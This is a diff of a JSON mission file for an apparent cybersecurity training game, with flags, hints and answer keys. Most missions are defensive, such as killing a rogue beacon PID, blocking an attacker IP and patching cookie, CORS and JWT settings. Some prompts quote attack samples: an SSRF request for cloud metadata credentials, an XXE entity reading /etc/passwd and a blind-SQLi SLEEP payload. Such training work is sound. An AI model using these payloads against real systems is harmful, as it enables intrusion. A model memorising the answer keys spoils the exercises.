+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Reversed Malware C2 Domain Recovery",
+      "prompt": "[CRYPTO LAB] Suspicious dropper hides a staging host backwards: \"}02_reppord_ver{sf\". Reverse it offline with \"rev\" to extract the flag!",
       "answers": [
-        "secure.cyberdeck.dev"
+        "fs{rev_dropper_20}"
       ],
-      "hint": "Use built-in command: rev <text>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: rev <string>",
       "toolHint": "rev",
-      "lesson": "Simple string reversal is commonly used in PowerShell and bash droppers to evade static IOC greps."
+      "lesson": "String reversal is widely used in shell and PowerShell scripts to dodge static grep IOC scans."
     },
     {
       "num": 21,
@@ -526,17 +1962,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
-      "domain": "Network Forensics",
-      "title": "SMB Lateral Movement Port",
-      "prompt": "Ransomware operators love scanning LANs for exposed Windows File Sharing (SMB). Which TCP port does modern direct SMB use?",
+      "category": "Forensics",
+      "domain": "Forensics & Incident Response",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Live Rogue Beacon Process Termination",
+      "prompt": "[⚡ LIVE ACTION] Run \"ps aux\" right now to hunt an active cryptominer/C2 beacon burning 89% CPU on workstation-01! Terminate the malicious PID LIVE with \"kill -9 <pid>\"!",
       "answers": [
-        "445",
-        "tcp/445",
-        "port 445"
+        "fs{beacon_pid_4821}"
       ],
-      "hint": "TCP port in the 440s targeted by EternalBlue and ransomware.",
-      "toolHint": "status",
-      "lesson": "Never expose TCP/445 to the public internet and segment SMB internally behind strict firewall rules."
+      "actionPatterns": [
+        "^kill\\s+(-9\\s+)?4821$"
+      ],
+      "actionExample": "kill -9 4821",
+      "hint": "Step 1: ps aux  (spot PID 4821 .xmr_beacon)  |  Step 2: kill -9 4821",
+      "toolHint": "kill",
+      "lesson": "Hunting live process trees (\"ps aux\") and terminating active implants stops ongoing C2 exfiltration immediately."
     },
     {
       "num": 22,
@@ -545,17 +1986,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
-      "domain": "Network Forensics",
-      "title": "RDP Brute-Force Port",
-      "prompt": "Automated botnets constantly brute-force exposed Windows Remote Desktop Protocol servers. What is RDP's default TCP port?",
+      "category": "Misc",
+      "domain": "Forensics & Firewall",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Live Attacker IP Firewall Block (auth.log)",
+      "prompt": "[⚡ LIVE ACTION] Hunt the brute-force attacker IP inside \"/var/log/auth.log\" using \"grep Failed /var/log/auth.log\", then BLOCK that exact attacker IP LIVE using \"ufw deny from <ip>\" (or \"nft drop <ip>\")!",
       "answers": [
-        "3389",
-        "tcp/3389",
-        "port 3389"
+        "fs{auth_brute_185}"
       ],
-      "hint": "Four-digit port starting with 33..",
-      "toolHint": "status",
-      "lesson": "Always place RDP behind a WireGuard VPN or Zero-Trust tunnel — never expose TCP/3389 publicly."
+      "actionPatterns": [
+        "^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+|iptables\\s+.*-s\\s+)185\\.220\\.101\\.45\\b"
+      ],
+      "actionExample": "ufw deny from 185.220.101.45",
+      "hint": "Step 1: grep Failed /var/log/auth.log  |  Step 2: ufw deny from 185.220.101.45",
+      "toolHint": "ufw",
+      "lesson": "Correlating auth.log brute-force bursts directly into UFW/nftables drop rules halts active credential stuffing."
     },
     {
       "num": 23,
@@ -564,16 +2010,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
-      "domain": "Web & OWASP",
-      "title": "Cookie JavaScript Protection Flag",
-      "prompt": "Which cookie attribute blocks document.cookie JavaScript access so an XSS bug cannot steal a user's session cookie?",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Live Session Cookie HttpOnly Lock",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"curl -i http://10.10.14.11/\" — the Set-Cookie header for \"fs_sess\" is missing HttpOnly! Lock cookies LIVE by executing \"patch cookie httponly\"!",
       "answers": [
-        "httponly",
-        "http-only"
+        "fs{patch_cookie_httponly}"
       ],
-      "hint": "Two words combined: Http + Only.",
-      "toolHint": "status",
-      "lesson": "Always pair HttpOnly, Secure, and SameSite=Strict/Lax on every authentication cookie."
+      "actionPatterns": [
+        "^patch\\s+cookie\\s+httponly$"
+      ],
+      "actionExample": "patch cookie httponly",
+      "hint": "Step 1: curl -i http://10.10.14.11/  |  Step 2: patch cookie httponly",
+      "toolHint": "patch",
+      "lesson": "HttpOnly blocks document.cookie JavaScript reads so XSS bugs cannot steal session tokens."
     },
     {
       "num": 24,
@@ -582,15 +2034,20 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Caesar Shift +5 Recovery",
-      "prompt": "SOC intercepted shifted alert label: \"GQZJ_YJFR\". Shift backwards by 5 (or +21) to recover the original phrase.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Caesar Shift +5 Log Recovery",
+      "prompt": "[CRYPTO LAB] SOC intercepted shifted alert tag: \"KX{GQZJ_YJFR_24}\". Shift backwards by 5 using \"caesar -5\" (or \"caesar-brute\") to capture the flag.",
       "answers": [
-        "blue_team"
+        "fs{blue_team_24}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: caesar -5 <text>",
       "toolHint": "caesar",
-      "lesson": "Caesar shifts preserve letter frequency and can be solved immediately by testing all 25 rotations."
+      "lesson": "Testing all 25 rotations cracks monoalphabetic Caesar shifts in milliseconds."
     },
     {
       "num": 25,
@@ -599,16 +2056,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
-      "domain": "DFIR & Logs",
-      "title": "Virtual Lab Briefing Check",
-      "prompt": "Inspect the sandboxed file \"signal_01.hex\" using \"cat signal_01.hex\", unwrap Hex -> Base64 using \"hex2txt\" then \"b64dec\", and submit the recovered flag.",
+      "category": "Forensics",
+      "domain": "DFIR & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Chained Virtual Artifact Unwrap (signal_01.hex)",
+      "prompt": "[FORENSICS LAB] Inspect \"/lab/evidence/signal_01.hex\" using \"cat signal_01.hex\", unwrap Hex -> Base64 using \"hex2txt\" then \"b64dec\", and capture the flag!",
       "answers": [
         "fs{signal_breach}",
         "signal_breach"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: cat signal_01.hex -> hex2txt <hex> -> b64dec <b64>",
       "toolHint": "cat",
-      "lesson": "Chained encoding (Hex wrapping Base64) is a classic real-world log & payload obfuscation pattern."
+      "lesson": "Chained Hex + Base64 encoding is a real-world log & loader obfuscation pattern."
     },
     {
       "num": 26,
@@ -617,15 +2079,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Network Forensics",
-      "title": "CIDR Broadcast Ceiling (/26)",
-      "prompt": "WAF Alert -> Rogue scanner originated inside subnet 192.168.40.64/26 (see \"cat waf_alert.log\"). Compute the exact IPv4 broadcast address of this subnet.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "CIDR Broadcast Ceiling Hunt (/26)",
+      "prompt": "[NETWORK LAB] Inspect \"cat waf_alert.log\" to find CONTAINED_SUBNET, then run \"cidr <subnet>\" to compute its exact IPv4 broadcast address!",
       "answers": [
         "192.168.40.127"
       ],
-      "hint": "Run built-in tool: cidr 192.168.40.64/26",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat waf_alert.log -> cidr 192.168.40.64/26",
       "toolHint": "cidr",
-      "lesson": "Accurate CIDR boundary calculation prevents accidentally blocking legitimate neighboring subnets in firewall rules."
+      "lesson": "Accurate CIDR boundary calculation prevents accidentally blocking neighboring production ranges."
     },
     {
       "num": 27,
@@ -634,16 +2101,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Network Forensics",
-      "title": "Usable Hosts in a /28 DMZ",
-      "prompt": "Your architect provisions a compact 10.20.30.16/28 DMZ segment. How many usable IPv4 host addresses fit inside a /28 subnet?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "DMZ Subnet Usable Host Count (/28)",
+      "prompt": "[NETWORK LAB] Architect provisioned DMZ segment 10.20.30.16/28. Run \"cidr 10.20.30.16/28\" and submit the exact count of usable host IPs!",
       "answers": [
         "14",
         "14 hosts"
       ],
-      "hint": "Run: cidr 10.20.30.16/28",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cidr 10.20.30.16/28 and check Usable Hosts.",
       "toolHint": "cidr",
-      "lesson": "A /28 has 16 total addresses minus 1 network address and 1 broadcast address = 14 usable hosts."
+      "lesson": "A /28 provides 16 total addresses minus network & broadcast = 14 usable hosts."
     },
     {
       "num": 28,
@@ -652,15 +2124,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Network Forensics",
-      "title": "Network Base Address (/25)",
-      "prompt": "An intrusion alert cites host 172.16.88.200 inside a /25 VLAN. What is the exact network base address of that /25 subnet?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "VLAN Network Base Isolation (/25)",
+      "prompt": "[NETWORK LAB] Intrusion alert cites host 172.16.88.200 inside a /25 VLAN. Run \"cidr 172.16.88.200/25\" and submit the exact network base IP to isolate that VLAN!",
       "answers": [
         "172.16.88.128"
       ],
-      "hint": "Run: cidr 172.16.88.200/25",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cidr 172.16.88.200/25 and read Network.",
       "toolHint": "cidr",
-      "lesson": "Knowing which half of a /24 an IP sits in lets incident responders isolate the exact VLAN rapidly."
+      "lesson": "Identifying the exact /25 half lets responders quarantine one VLAN cleanly."
     },
     {
       "num": 29,
@@ -669,16 +2146,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Chained Hex -> Base64 Payload",
-      "prompt": "Proxy log captured double-wrapped beacon: \"526c4e3751306842535535665130784651564a39\". Unwrap Hex first, then Base64.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Chained Hex -> Base64 Payload Unwrap",
+      "prompt": "[CRYPTO LAB] Proxy log captured double-wrapped beacon: \"526c4e3751306842535535665130784651564a664d6a6c39\". Unwrap Hex first, then Base64 (or use \"autodecode\")!",
       "answers": [
-        "fs{chain_clear}",
-        "chain_clear"
+        "fs{chain_clear_29}"
       ],
-      "hint": "First hex2txt <payload>, then b64dec <result>.",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: hex2txt <payload> -> b64dec <result>  (or autodecode <payload>)",
       "toolHint": "hex2txt",
-      "lesson": "Multi-stage decoders are everyday work for SOC analysts triaging encoded HTTP and PowerShell commands."
+      "lesson": "Multi-stage decoders are daily tools for SOC analysts triaging obfuscated HTTP beacons."
     },
     {
       "num": 30,
@@ -687,15 +2168,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Chained URL -> Base64 Token",
-      "prompt": "Captured query parameter: \"?s=%55%45%46%44%53%30%56%55%58%30%64%56%51%56%4A%45\". Run urldec then b64dec to extract the plaintext.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Chained URL -> Base64 OAuth Param",
+      "prompt": "[CRYPTO LAB] Captured query parameter: \"%52%6C%4E%37%55%45%46%44%53%30%56%55%58%30%64%56%51%56%4A%45%58%7A%4D%77%66%51%3D%3D\". Chain \"urldec\" then \"b64dec\" to capture the flag!",
       "answers": [
-        "packet_guard"
+        "fs{packet_guard_30}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: urldec <val> -> b64dec <val>",
       "toolHint": "urldec",
-      "lesson": "Always decode transport layers (URL) before content layers (Base64) during web log forensics."
+      "lesson": "Always unwrap transport encoding (URL) before payload encoding (Base64)."
     },
     {
       "num": 31,
@@ -704,16 +2190,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Cloud Metadata SSRF Class",
-      "prompt": "WAF Alert -> GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ — Name this 4-letter OWASP vulnerability class.",
+      "category": "Web",
+      "domain": "Web & Cloud Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live SSRF Cloud Metadata Probe (10.10.30.33)",
+      "prompt": "[WEB LAB] Probe the vulnerable fetcher at \"curl -i http://10.10.30.33/fetch?url=http://169.254.169.254/latest/meta-data/\" (or inspect /var/log/nginx/access.log) and capture the exposed IMDSv1 AuditFlag!",
       "answers": [
-        "ssrf",
-        "server-side request forgery"
+        "fs{ssrf_imdsv1_block}",
+        "fs{ssrf_imds_31}"
       ],
-      "hint": "Forcing a target server to fetch internal or cloud metadata URLs.",
-      "toolHint": "status",
-      "lesson": "Block private/link-local IPs (169.254.0.0/16, 127.0.0.0/8, 10.0.0.0/8) and require IMDSv2 on cloud instances."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: curl -i http://10.10.30.33/fetch?url=http://169.254.169.254/latest/meta-data/",
+      "toolHint": "curl",
+      "lesson": "Blocking 169.254.0.0/16 & enforcing IMDSv2 stops SSRF metadata credential theft."
     },
     {
       "num": 32,
@@ -722,16 +2213,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Wildcard Credentials Header Flaw",
-      "prompt": "Header Audit -> API echoes \"Access-Control-Allow-Origin: https://untrusted.test\" paired with \"Access-Control-Allow-Credentials: true\". Name this 4-letter web security mechanism.",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live CORS Reflected Origin Audit & Fix",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl -i http://10.10.50.90/api/me\" — it reflects untrusted Origin with Allow-Credentials: true! Seal CORS LIVE with \"patch cors allowlist\"!",
       "answers": [
-        "cors",
-        "cross-origin resource sharing"
+        "fs{cors_reflect_creds}",
+        "fs{patch_cors_allowlist}"
       ],
-      "hint": "4-letter browser cross-origin policy acronym.",
-      "toolHint": "status",
-      "lesson": "Never dynamically reflect arbitrary Origin headers alongside Access-Control-Allow-Credentials: true."
+      "actionPatterns": [
+        "^patch\\s+cors\\s+allowlist$"
+      ],
+      "actionExample": "patch cors allowlist",
+      "hint": "Step 1: curl -i http://10.10.50.90/api/me  |  Step 2: patch cors allowlist",
+      "toolHint": "patch",
+      "lesson": "Never reflect arbitrary Origin headers alongside Access-Control-Allow-Credentials: true."
     },
     {
       "num": 33,
@@ -740,15 +2238,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "JWT Claim Inspection",
-      "prompt": "Inspect this intercepted JWT using \"jwtdec\": \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbmFseXN0Iiwic2NvcGUiOiJhdWRpdCIsImZsYWciOiJKV1RfVkVSSUZJRUQifQ.sig\". What is the value of the \"flag\" claim?",
+      "category": "Web",
+      "domain": "Web & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Intercepted JWT Claim Extraction",
+      "prompt": "[CRYPTO/WEB LAB] Inspect this intercepted JWT using \"jwtdec\": \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbmFseXN0Iiwic2NvcGUiOiJhdWRpdCIsImZsYWciOiJGU3tKV1RfVkVSSUZJRURfMzN9In0.sig\". Submit the exact flag claim!",
       "answers": [
-        "jwt_verified"
+        "fs{jwt_verified_33}"
       ],
-      "hint": "Run built-in tool: jwtdec <token>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: jwtdec <token>",
       "toolHint": "jwtdec",
-      "lesson": "JWT payloads are only Base64URL encoded — never store secrets inside JWT claims and always verify signatures server-side."
+      "lesson": "JWT payloads are only Base64URL encoded — never store secrets inside JWT claims."
     },
     {
       "num": 34,
@@ -757,17 +2260,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "JWT Algorithm None Pitfall",
-      "prompt": "Legacy JWT libraries once accepted unsigned tokens when the header field \"alg\" was modified to what 4-letter value?",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live JWT Algorithm Pinning Fix",
+      "prompt": "[⚡ LIVE ACTION] Audit \"/opt/app/jwt_verify.js\" via \"cat /opt/app/jwt_verify.js\" — it trusts dynamic hdr.alg (allowing alg:none & HS256 downgrade!). Patch it LIVE with \"patch jwt pin=RS256\"!",
       "answers": [
-        "none",
-        "\"none\"",
-        "alg none"
+        "fs{patch_jwt_rs256}"
       ],
-      "hint": "Literally the word meaning zero algorithm.",
-      "toolHint": "jwtdec",
-      "lesson": "Always pin an explicit allowlist of cryptographic algorithms (e.g., EdDSA or RS256) in your JWT verifier."
+      "actionPatterns": [
+        "^patch\\s+jwt\\s+pin=(rs256|eddsa)$"
+      ],
+      "actionExample": "patch jwt pin=RS256",
+      "hint": "Step 1: cat /opt/app/jwt_verify.js  |  Step 2: patch jwt pin=RS256",
+      "toolHint": "patch",
+      "lesson": "Always pin an explicit verification algorithm allowlist server-side instead of trusting token headers."
     },
     {
       "num": 35,
@@ -776,17 +2284,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Direct Object Reference Flaw",
-      "prompt": "API Audit -> Changing /api/invoices/1042 to /api/invoices/1043 returns another customer's receipt because ownership was not checked. Name this 4-letter vulnerability.",
+      "category": "Web",
+      "domain": "Web & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Access Log IDOR Ownership Bypass Hunt",
+      "prompt": "[WEB FORENSICS] Grep \"/var/log/nginx/access.log\" for \"invoices\" (\"grep invoices /var/log/nginx/access.log\") to catch tenant 1042 accessing invoice 1043 and capture the FS{...} incident tag!",
       "answers": [
-        "idor",
-        "bola",
-        "insecure direct object reference"
+        "fs{idor_inv_1043}"
       ],
-      "hint": "4-letter acronym (OWASP API1 / BOLA or classic IDOR).",
-      "toolHint": "status",
-      "lesson": "Enforce server-side object ownership checks on every single record fetch, update, and delete."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep invoices /var/log/nginx/access.log",
+      "toolHint": "grep",
+      "lesson": "Enforce server-side object ownership checks (WHERE id=? AND owner=session.uid) on every record."
     },
     {
       "num": 36,
@@ -795,17 +2306,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Time-Based Blind SQLi Detection",
-      "prompt": "Access Log -> GET /search?q=1%27+AND+SLEEP(5)--+- caused consistent 5012ms latency spikes. Name this specific 4-letter injection class.",
+      "category": "Web",
+      "domain": "Web & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Blind SQLi Latency Anomaly Hunt",
+      "prompt": "[WEB FORENSICS] Search \"/var/log/nginx/access.log\" for \"SLEEP\" (\"grep SLEEP /var/log/nginx/access.log\") to catch a 5-second blind SQLi latency spike and capture its FS{...} tag!",
       "answers": [
-        "sqli",
-        "sql injection",
-        "blind sqli"
+        "fs{blind_sqli_5018}"
       ],
-      "hint": "Abbreviation for SQL Injection.",
-      "toolHint": "status",
-      "lesson": "Parameterized prepared statements separate SQL syntax from user values, stopping SQLi completely."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep SLEEP /var/log/nginx/access.log",
+      "toolHint": "grep",
+      "lesson": "Parameterized prepared statements separate SQL syntax from user inputs permanently."
     },
     {
       "num": 37,
@@ -814,17 +2328,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Cross-Site Request Forgery Defense",
-      "prompt": "Which 4-letter web attack abuses a victim's ambient session cookies from a third-party site, mitigated via SameSite cookies and synchronizer tokens?",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live SameSite Anti-CSRF Cookie Hardening",
+      "prompt": "[⚡ LIVE ACTION] Review \"curl -i http://10.10.14.11/\" — fs_sess lacks SameSite protection against cross-site POST forgery. Enforce SameSite LIVE via \"patch cookie samesite=strict\"!",
       "answers": [
-        "csrf",
-        "xsrf",
-        "cross-site request forgery"
+        "fs{patch_cookie_samesite}"
       ],
-      "hint": "4-letter acronym defended by SameSite=Strict and anti-forgery tokens.",
-      "toolHint": "status",
-      "lesson": "Combine SameSite=Lax/Strict cookies with per-session cryptographic tokens on all state-changing POST routes."
+      "actionPatterns": [
+        "^patch\\s+cookie\\s+samesite=(strict|lax)$"
+      ],
+      "actionExample": "patch cookie samesite=strict",
+      "hint": "Execute live command: patch cookie samesite=strict",
+      "toolHint": "patch",
+      "lesson": "Combine SameSite=Strict/Lax cookies with per-session synchronizer tokens on state-changing routes."
     },
     {
       "num": 38,
@@ -833,16 +2352,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "XML External Entity Exposure",
-      "prompt": "An upload parser processes SVG/DOCX XML with <!DOCTYPE foo [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>. Name this 3-letter vulnerability.",
+      "category": "Web",
+      "domain": "Web & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "WAF XML External Entity Probe Hunt",
+      "prompt": "[WEB FORENSICS] Search \"/var/log/waf.log\" for \"ENTITY\" (\"grep ENTITY /var/log/waf.log\") to inspect the blocked XXE DTD probe and capture its FS{...} tag!",
       "answers": [
-        "xxe",
-        "xml external entity"
+        "fs{xxe_dtd_blocked}"
       ],
-      "hint": "3-letter acronym for XML External Entity.",
-      "toolHint": "status",
-      "lesson": "Disable DTD processing and external entity resolution in every XML parser across your backend stack."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep ENTITY /var/log/waf.log",
+      "toolHint": "grep",
+      "lesson": "Disable DTD/DOCTYPE and external entity resolution in every XML parser."
     },
     {
       "num": 39,
@@ -851,17 +2374,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Forensics",
       "domain": "Network Forensics",
-      "title": "Stealth TCP Xmas Scan Flags",
-      "prompt": "IDS alert shows TCP packets arriving with FIN + PSH + URG flags lit simultaneously to probe closed ports. What festive 4-letter name identifies this Nmap scan?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Xmas Scan PCAP Forensics",
+      "prompt": "[FORENSICS LAB] Inspect \"pcap syn_xmas.pcap\" to locate the anomalous [FPU] (FIN+PSH+URG) stealth probe and capture its FS{...} flag!",
       "answers": [
-        "xmas",
-        "xmas scan",
-        "christmas"
+        "fs{pcap_xmas_fpu}"
       ],
-      "hint": "Named because the packet flags are \"lit up like a tree\".",
-      "toolHint": "status",
-      "lesson": "Stateful firewalls drop anomalous flag combinations like FIN+PSH+URG immediately before reaching hosts."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: pcap syn_xmas.pcap and read the [FPU] packet line.",
+      "toolHint": "pcap",
+      "lesson": "Stateful firewalls drop malformed TCP flag combinations like FIN+PSH+URG at the perimeter."
     },
     {
       "num": 40,
@@ -870,17 +2396,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Forensics",
       "domain": "Network Forensics",
-      "title": "Half-Open SYN Scan Technique",
-      "prompt": "Firewall logs show rapid TCP SYN packets to 1,000 ports followed immediately by RST without completing the 3-way handshake. What 3-letter scan type is this?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Live RDP SYN Burst PCAP Hunt",
+      "prompt": "[FORENSICS LAB] Inside \"pcap syn_xmas.pcap\", inspect the half-open TCP SYN probe targeting port 3389 and capture its FS{...} flag!",
       "answers": [
-        "syn",
-        "syn scan",
-        "half-open"
+        "fs{pcap_syn_3389}"
       ],
-      "hint": "Named after the first TCP handshake flag (Nmap -sS).",
-      "toolHint": "status",
-      "lesson": "TCP SYN flood protection (tcp_syncookies=1) and port-scan rate limits neutralize reconnaissance bursts."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: pcap syn_xmas.pcap and read the port 3389 probe line.",
+      "toolHint": "pcap",
+      "lesson": "Enabling tcp_syncookies=1 and placing RDP behind WireGuard neutralizes internet SYN scanning."
     },
     {
       "num": 41,
@@ -889,17 +2418,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Forensics",
       "domain": "Network Forensics",
-      "title": "Layer-2 MITM Protocol Abuse",
-      "prompt": "LAN sensor reports two different MAC addresses claiming the default gateway IPv4 address 192.168.1.1 every 2 seconds. Name the 3-letter protocol being spoofed.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Layer-2 ARP Poisoning PCAP Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"pcap arp_mitm.pcap\" to identify the spoofed gateway MAC address claiming 192.168.1.1 and submit its FS{...} flag!",
       "answers": [
-        "arp",
-        "arp spoofing",
-        "arp poisoning"
+        "fs{arp_mitm_deadbeef}",
+        "de:ad:be:ef:13:37"
       ],
-      "hint": "Address Resolution Protocol at Layer 2.",
-      "toolHint": "status",
-      "lesson": "Enable Dynamic ARP Inspection (DAI) on managed switches and enforce end-to-end TLS/VPN encryption."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: pcap arp_mitm.pcap and spot the duplicate spoofed MAC!",
+      "toolHint": "pcap",
+      "lesson": "Dynamic ARP Inspection (DAI) + end-to-end TLS/VPN encryption stop LAN Layer-2 MITM hijacking."
     },
     {
       "num": 42,
@@ -908,16 +2441,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Network Forensics",
-      "title": "DNS Zone Transfer Audit",
-      "prompt": "Recon log shows an external host requesting a full copy of every internal subdomain from a misconfigured nameserver. Name this 4-letter DNS query type.",
+      "category": "OSINT",
+      "domain": "OSINT & DNS",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Live DNS Zone Transfer Leak Inspection",
+      "prompt": "[OSINT LAB] Inspect \"dig mirage.fs.local\" for the misconfigured AXFR zone-transfer shadow-ops TXT leak and capture the FS{...} flag!",
       "answers": [
-        "axfr",
-        "zone transfer"
+        "fs{dns_axfr_zone_99}"
       ],
-      "hint": "Four letters starting with AX.. (dig axfr).",
-      "toolHint": "status",
-      "lesson": "Restrict AXFR zone transfers strictly to authorized secondary nameserver IPs authenticated with TSIG keys."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dig mirage.fs.local and check the shadow-ops record.",
+      "toolHint": "dig",
+      "lesson": "Restrict DNS AXFR zone transfers strictly to TSIG-authenticated secondary nameservers."
     },
     {
       "num": 43,
@@ -926,17 +2463,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Network Forensics",
-      "title": "Tor Local SOCKS5 Port",
-      "prompt": "You are configuring ProxyChains-NG to route OSINT lookups cleanly through the local Tor daemon. What is Tor's default localhost SOCKS5 port?",
+      "category": "Forensics",
+      "domain": "Forensics & Incident Response",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Cron Reverse-Shell Process Eradication",
+      "prompt": "[⚡ LIVE ACTION] Run \"ps aux\" & \"ss -tulnp\" to locate the second rogue process: a bash reverse shell connected to 198.51.100.77:4444! Terminate its exact PID LIVE via \"kill -9 <pid>\"!",
       "answers": [
-        "9050",
-        "127.0.0.1:9050",
-        "port 9050"
+        "fs{revshell_pid_5190}"
       ],
-      "hint": "Four-digit port starting with 90.. used by the Tor service.",
-      "toolHint": "status",
-      "lesson": "Always enable proxy_dns in proxychains.conf so DNS lookups route through the tunnel instead of leaking to your ISP."
+      "actionPatterns": [
+        "^kill\\s+(-9\\s+)?5190$"
+      ],
+      "actionExample": "kill -9 5190",
+      "hint": "Step 1: ps aux (find PID 5190)  |  Step 2: kill -9 5190",
+      "toolHint": "kill",
+      "lesson": "Inspecting both process trees and ESTAB sockets catches active reverse shells before lateral spread."
     },
     {
       "num": 44,
@@ -945,17 +2487,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cloud & IAM",
-      "title": "AWS S3 Public Exposure Term",
-      "prompt": "Cloud posture scanner flags a storage bucket readable by \"http://acs.amazonaws.com/groups/global/AllUsers\". What 3-letter access mechanism was misconfigured?",
+      "category": "Web",
+      "domain": "Cloud & Web Lab",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live S3 Public Bucket ACL Audit & Seal",
